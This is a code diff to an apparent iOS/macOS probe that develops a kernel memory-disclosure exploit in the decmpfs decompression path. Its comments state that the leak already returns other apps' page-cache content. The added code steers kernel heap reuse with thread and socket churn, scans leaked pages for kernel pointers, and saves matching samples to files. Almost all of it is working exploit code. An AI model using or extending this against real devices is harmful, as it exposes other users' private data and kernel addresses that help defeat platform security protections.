@@ -9,8 +9,13 @@
 // chunk1 and the unwritten tail of chunk0's 64 KiB output window — bytes the
 // 128 KiB output buffer held before — is returned to userspace.
 //
-// Everything stays inside this app's own container; only open/fsetxattr/
-// fchflags/mmap/madvise/msync/read are used.
+// v3: the leak works (64 samples of recycled pages: other apps' page-cache
+// content).  Now we try to STEER which pages the 128 KiB output buffer gets:
+//   p0  baseline
+//   p1  thread churn (kernel stacks) + wait (stack_collect -> kmem_free)
+//   p2  socket churn
+//   p3  long run (512 loops)
+// Any sample that shows a kernel-pointer-shaped qword is saved as leak_<phase>_<it>.bin.
 
 #import <Foundation/Foundation.h>
 #import <fcntl.h>
@@ -18,15 +23,16 @@
 #import <errno.h>
 #import <string.h>
 #import <stdint.h>
+#import <pthread.h>
 #import <sys/mman.h>
 #import <sys/stat.h>
 #import <sys/xattr.h>
+#import <sys/socket.h>
 #import "ProbeLog.h"
 #import "Probes.h"
 
 #define DEC_CHUNK 65536u
 #define DEC_SIZE  (2u * DEC_CHUNK)
-#define DEC_LOOPS 64
 
 static uint8_t g_rsrc[12 + 17 + 1 + DEC_CHUNK];
 static uint8_t g_readbuf[DEC_SIZE];
@@ -46,6 +52,70 @@ static int DecPtrClass(uint64_t q) {
     if (q >= 0xffffffde00000000ULL && q < 0xfffffff000000000ULL) return 2;
     if (q >= 0xfffffe0000000000ULL && q < 0xffffffe000000000ULL) return 3;
     return 0;
+}
+
+static pthread_mutex_t g_save_lock = PTHREAD_MUTEX_INITIALIZER;
+
+typedef struct {
+    const char *phase;
+    uint64_t  kern_total;
+    int       saved;
+    int       best_i;
+    uint64_t  best_nz;
+    uint64_t  first_s, first_h, first_k;
+} DecStats;
+
+// One "phase": run nloops decode iterations on the mapped file and report.
+static void DecRounds(const char *phase, uint8_t *m, int nloops,
+                      NSString *docs, DecStats *st) {
+    for (int it = 0; it < nloops; it++) {
+        madvise(m, DEC_SIZE, MADV_WILLNEED);
+        volatile uint8_t touch = m[DEC_CHUNK];
+        (void)touch;
+
+        const uint8_t *leak = m + 16;       // chunk0 wrote 16 bytes only
+        size_t n = DEC_CHUNK - 16;
+        uint64_t nz = 0, cs = 0, ch = 0, ck = 0;
+        for (size_t k = 0; k < n; k++) if (leak[k]) nz++;
+        for (size_t k = 0; k + 8 <= n; k += 8) {
+            uint64_t q; memcpy(&q, leak + k, 8);
+            int c = DecPtrClass(q);
+            if (c == 1) { cs++; if (!st->first_s) st->first_s = q; }
+            else if (c == 2) { ch++; if (!st->first_h) st->first_h = q; }
+            else if (c == 3) { ck++; if (!st->first_k) st->first_k = q; }
+        }
+
+        int sanity_aa = (m[0] == 0xAA && m[1] == 0xAA && m[15] == 0xAA);
+        int sanity_bb = (m[DEC_CHUNK + 1] == 0xBB);
+        int own_fill = (leak[0] == 0xBB && leak[1] == 0xBB && leak[2] == 0xBB && leak[3] == 0xBB);
+
+        [[ProbeLog shared] log:@"decmpfs: %s it=%d nz=%llu s=%llu h=%llu km=%llu aa=%d bb=%d head=%08x",
+            phase, it, (unsigned long long)nz, (unsigned long long)cs, (unsigned long long)ch,
+            (unsigned long long)ck, sanity_aa, sanity_bb,
+            (unsigned)(leak[0] | leak[1]<<8 | leak[2]<<16 | leak[3]<<24)];
+
+        if ((int)nz > (int)st->best_nz) { st->best_nz = nz; st->best_i = it; }
+
+        int interesting = (cs + ch + ck) > 0;
+        if ((!own_fill && nz > 256 && st->saved < 10) || (interesting && st->saved < 20)) {
+            NSString *fn = [NSString stringWithFormat:@"leak_%s_%02d.bin", phase, it];
+            NSData *d = [NSData dataWithBytes:leak length:n];
+            if ([d writeToFile:[docs stringByAppendingPathComponent:fn] atomically:YES]) st->saved++;
+        }
+        st->kern_total += cs + ch + ck;
+
+        msync(m, DEC_SIZE, MS_INVALIDATE);   // evict; next loop decodes again
+    }
+}
+
+static void *DecThreadFn(void *arg) {
+    (void)arg;
+    for (int i = 0; i < 8; i++) {
+        volatile int x = getpid();
+        (void)x;
+        usleep(1000);
+    }
+    return NULL;
 }
 
 void ProbeDecmpfs(void) {
@@ -117,58 +187,55 @@ void ProbeDecmpfs(void) {
         return;
     }
 
-    uint64_t best_nz = 0;
-    int best_i = -1;
-    uint64_t kern_total = 0;
-    int saved = 0;
+    DecStats st;
+    memset(&st, 0, sizeof st);
+    st.best_i = -1;
 
-    // first value seen per class, for the log
-    uint64_t first_s = 0, first_h = 0, first_k = 0;
+    // p0: baseline 64 loops
+    DecRounds("p0", m, 64, docs, &st);
+    [[ProbeLog shared] log:@"decmpfs: phase p0 done kern=%llu saved=%d best_nz=%llu",
+        (unsigned long long)st.kern_total, st.saved, (unsigned long long)st.best_nz];
+    st.kern_total = 0; st.saved = 0; st.best_nz = 0; st.best_i = -1;
 
-    for (int it = 0; it < DEC_LOOPS; it++) {
-        madvise(m, DEC_SIZE, MADV_WILLNEED);
-        volatile uint8_t touch = m[DEC_CHUNK];
-        (void)touch;
-
-        const uint8_t *leak = m + 16;       // chunk0 wrote 16 bytes only
-        size_t n = DEC_CHUNK - 16;
-        uint64_t nz = 0, cs = 0, ch = 0, ck = 0;
-        for (size_t k = 0; k < n; k++) if (leak[k]) nz++;
-        for (size_t k = 0; k + 8 <= n; k += 8) {
-            uint64_t q; memcpy(&q, leak + k, 8);
-            int c = DecPtrClass(q);
-            if (c == 1) { cs++; if (!first_s) first_s = q; }
-            else if (c == 2) { ch++; if (!first_h) first_h = q; }
-            else if (c == 3) { ck++; if (!first_k) first_k = q; }
+    // p1: thread churn — kernel stacks, then wait for stack_collect to kmem_free
+    {
+        pthread_t th[48];
+        int made = 0;
+        for (int i = 0; i < 48; i++) {
+            if (pthread_create(&th[i], NULL, DecThreadFn, NULL) == 0) made++;
         }
-
-        int sanity_aa = (m[0] == 0xAA && m[1] == 0xAA && m[15] == 0xAA);
-        int sanity_bb = (m[DEC_CHUNK + 1] == 0xBB);
-        int own_fill = (leak[0] == 0xBB && leak[1] == 0xBB && leak[2] == 0xBB && leak[3] == 0xBB);
-
-        [[ProbeLog shared] log:@"decmpfs: it=%d nz=%llu s=%llu h=%llu km=%llu aa=%d bb=%d head=%08x",
-            it, (unsigned long long)nz, (unsigned long long)cs, (unsigned long long)ch,
-            (unsigned long long)ck, sanity_aa, sanity_bb,
-            (unsigned)(leak[0] | leak[1]<<8 | leak[2]<<16 | leak[3]<<24)];
-
-        if (cs && !first_s) first_s = 0;
-        if ((int)nz > (int)best_nz) { best_nz = nz; best_i = it; }
-
-        // Keep rounds that are neither our own 0xBB fill nor empty.
-        if (!own_fill && nz > 256 && saved < 10) {
-            NSString *fn = [NSString stringWithFormat:@"leak_%02d.bin", it];
-            NSData *d = [NSData dataWithBytes:leak length:n];
-            if ([d writeToFile:[docs stringByAppendingPathComponent:fn] atomically:YES]) saved++;
-        }
-        kern_total += cs + ch + ck;
-
-        msync(m, DEC_SIZE, MS_INVALIDATE);   // evict; next loop decodes again
+        for (int i = 0; i < made; i++) pthread_join(th[i], NULL);
+        [[ProbeLog shared] log:@"decmpfs: p1 spawned+joined %d threads, sleeping 4s for stack_collect", made];
+        sleep(4);
+        DecRounds("p1", m, 64, docs, &st);
+        [[ProbeLog shared] log:@"decmpfs: phase p1 done kern=%llu saved=%d best_nz=%llu",
+            (unsigned long long)st.kern_total, st.saved, (unsigned long long)st.best_nz];
+        st.kern_total = 0; st.saved = 0; st.best_nz = 0; st.best_i = -1;
     }
 
-    [[ProbeLog shared] log:@"decmpfs: summary loops=%d best_nz=%llu at it=%d kernptr_total=%llu saved=%d",
-        DEC_LOOPS, (unsigned long long)best_nz, best_i, (unsigned long long)kern_total, saved];
-    [[ProbeLog shared] log:@"decmpfs: first_s=0x%016llx first_h=0x%016llx first_k=0x%016llx",
-        (unsigned long long)first_s, (unsigned long long)first_h, (unsigned long long)first_k];
+    // p2: socket churn — open 256 UDP sockets then close them
+    {
+        int sv[256];
+        int made = 0;
+        for (int i = 0; i < 256; i++) {
+            sv[i] = socket(AF_INET, SOCK_DGRAM, 0);
+            if (sv[i] >= 0) made++;
+        }
+        for (int i = 0; i < 256; i++) if (sv[i] >= 0) close(sv[i]);
+        [[ProbeLog shared] log:@"decmpfs: p2 made+closed %d sockets", made];
+        DecRounds("p2", m, 64, docs, &st);
+        [[ProbeLog shared] log:@"decmpfs: phase p2 done kern=%llu saved=%d best_nz=%llu",
+            (unsigned long long)st.kern_total, st.saved, (unsigned long long)st.best_nz];
+        st.kern_total = 0; st.saved = 0; st.best_nz = 0; st.best_i = -1;
+    }
+
+    // p3: long run 512 loops
+    DecRounds("p3", m, 512, docs, &st);
+    [[ProbeLog shared] log:@"decmpfs: phase p3 done kern=%llu saved=%d best_nz=%llu",
+        (unsigned long long)st.kern_total, st.saved, (unsigned long long)st.best_nz];
+
+    [[ProbeLog shared] log:@"decmpfs: summary first_s=0x%016llx first_h=0x%016llx first_k=0x%016llx",
+        (unsigned long long)st.first_s, (unsigned long long)st.first_h, (unsigned long long)st.first_k];
 
     munmap(m, DEC_SIZE);
     close(fd);
